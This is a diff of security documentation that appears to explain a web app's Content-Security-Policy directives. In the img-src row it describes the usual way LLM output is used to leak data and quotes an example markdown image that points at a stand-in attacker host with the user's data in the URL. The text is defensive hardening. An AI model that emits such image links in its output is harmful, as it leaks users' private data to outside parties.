@@ -88,7 +88,7 @@ Keying the per-account limit by address as well means a stranger hammering your 
 | Directive | Effect |
 |---|---|
 | `script-src 'self'` | Only the app's own bundled scripts. An injected `<script>` or `onclick=` does not run. The one inline script in `index.html` was moved to a file to make this possible |
-| `img-src 'self' data: blob:` | No images from other sites. This closes the standard LLM exfiltration route: model output containing `![](https://attacker/?q=<your data>)`, which the browser would otherwise fetch |
+| `img-src 'self' data: blob:` | No images from other sites. This closes the standard LLM exfiltration route: model output containing `![](https://attacker/?q=<your data>)`, which the browser would otherwise fetch. Images that chat replies show from the web are checked copies served by the API, so this did not have to be widened ([chat-images.md](chat-images.md)) |
 | `connect-src 'self'` | `fetch`, WebSocket and EventSource only to the app's own API |
 | `frame-ancestors 'self'` | Nobody else can frame the app (clickjacking) |
 | `style-src ... 'unsafe-inline'` | Allowed: React and the graph library set inline styles, and styles cannot run code |
